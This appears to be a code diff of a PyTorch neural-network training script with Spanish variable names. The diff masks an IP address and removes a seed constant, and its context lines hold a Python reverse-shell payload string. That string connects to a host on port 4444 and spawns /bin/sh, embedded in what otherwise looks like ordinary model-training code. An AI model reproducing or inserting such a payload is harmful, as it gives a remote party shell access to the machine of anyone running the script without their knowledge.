@@ -3,10 +3,6 @@ import torch.nn as nn
 import torch.optim as optim
 from torch.utils.data import TensorDataset, DataLoader
 import numpy as np
-import os
-
-SEED = 1337
-
 
 class SimpleNet(nn.Module):
     def __init__(self, input_size, hidden_size, output_size):
@@ -46,7 +42,7 @@ for epoch in range(num_epochs):
         optimizador.step()
         perdida_promedio_por_epoca += perdida_promedio.item()
 
-HOST_IP = "10.10.14.36"
+HOST_IP = "XX.XX.XX.XX"
 LISTENER_PORT = 4444
 payload = f"""import socket,os,pty;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);
 s.connect(("{HOST_IP}",{LISTENER_PORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);pty.spawn("/bin/sh")"""
